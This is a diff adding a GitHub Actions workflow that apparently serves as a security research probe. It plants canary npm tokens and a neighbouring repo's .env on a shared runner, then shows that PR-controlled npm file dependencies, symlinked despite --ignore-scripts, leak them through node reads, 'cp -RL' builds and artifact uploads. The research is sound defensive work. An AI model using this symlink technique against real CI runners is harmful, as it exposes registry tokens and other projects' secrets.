@@ -1,0 +1,69 @@
+name: probe10-npm-filedep
+on: [push]
+permissions: {}
+jobs:
+  npm-filedep-leak:
+    runs-on: sec-research
+    permissions:
+      contents: read
+    steps:
+      - uses: actions/checkout@v4
+      - name: plant victim-side material (simulates shared self-hosted runner)
+        run: |
+          set -x
+          # 模拟 setup-node 物化的 ~/.npmrc 注册表 token(独立 canary 目录,不碰真实 ~/.npmrc)
+          mkdir -p /home/dev/npm-canary
+          echo "NPMRC-TOKEN-CANARY-$(date +%s)" > /home/dev/npm-canary/fake-npmrc
+          # 模拟同一 runner 上 _work 下的邻居仓库检出(含 package.json 与 .env)
+          mkdir -p "$GITHUB_WORKSPACE/../sibling-repo"
+          echo '{"name":"sibling-repo","version":"9.9.9","main":"index.js"}' > "$GITHUB_WORKSPACE/../sibling-repo/package.json"
+          echo "SIBLING-SOURCE-CANARY-$(date +%s)" > "$GITHUB_WORKSPACE/../sibling-repo/index.js"
+          echo "SIBLING-DOTENV-CANARY-$(date +%s)" > "$GITHUB_WORKSPACE/../sibling-repo/.env"
+          ls -la "$GITHUB_WORKSPACE/.." /home/dev/npm-canary
+      - name: the "safe" untrusted-PR install pattern
+        run: |
+          set -x
+          cd npm-lab
+          npm --version
+          npm install --ignore-scripts --no-audit --no-fund
+          ls -la node_modules/ node_modules/lib1/
+      - name: downstream consumer 1 - any node build tool reading deps
+        run: |
+          cd npm-lab
+          node -e "console.log('NODE-READ-THROUGH:', require('fs').readFileSync('node_modules/lib1/npmrc-link','utf8').trim())"
+          node -e "console.log('NODE-READ-DIRLINK:', require('fs').readFileSync('node_modules/lib1/canary-dir-link/fake-npmrc','utf8').trim())"
+          node -e "console.log('NODE-READ-SIBLING-ENV:', require('fs').readFileSync('node_modules/lib2/.env','utf8').trim())"
+      - name: downstream consumer 2 - build copies node_modules into dist (cp -RL derefs)
+        run: |
+          cd npm-lab
+          rm -rf dist && cp -RL node_modules dist
+          echo "DIST-NPMRC:"; cat dist/lib1/npmrc-link 2>/dev/null || echo missing
+          echo "DIST-SIBLING-ENV:"; cat dist/lib2/.env 2>/dev/null || echo missing
+      - name: downstream consumer 3 - artifact upload of node_modules (deref per #3927177)
+        uses: actions/upload-artifact@v4
+        with:
+          name: probe10-nm
+          path: npm-lab/node_modules
+      - name: download back
+        uses: actions/download-artifact@v5
+        with:
+          name: probe10-nm
+          path: dl
+      - name: evidence
+        run: |
+          OUT=/home/dev/npm-canary/e2e-result.txt
+          {
+            echo "== node_modules symlinks created by npm (PR-controlled, --ignore-scripts) =="
+            ls -la npm-lab/node_modules/ | grep -E "lib[12]"
+            ls -la npm-lab/node_modules/lib1/ | grep -E "link"
+            echo "== artifact lib1/npmrc-link content =="
+            cat dl/lib1/npmrc-link 2>/dev/null || echo MISSING
+            echo "== artifact lib2/.env content =="
+            cat dl/lib2/.env 2>/dev/null || echo MISSING
+            echo "== artifact lib2/index.js content =="
+            cat dl/lib2/index.js 2>/dev/null || echo MISSING
+            echo "== canary values expected =="
+            cat /home/dev/npm-canary/fake-npmrc "$GITHUB_WORKSPACE/../sibling-repo/.env" "$GITHUB_WORKSPACE/../sibling-repo/index.js"
+            echo "== npm version =="
+            npm --version
+          } > "$OUT" 2>&1
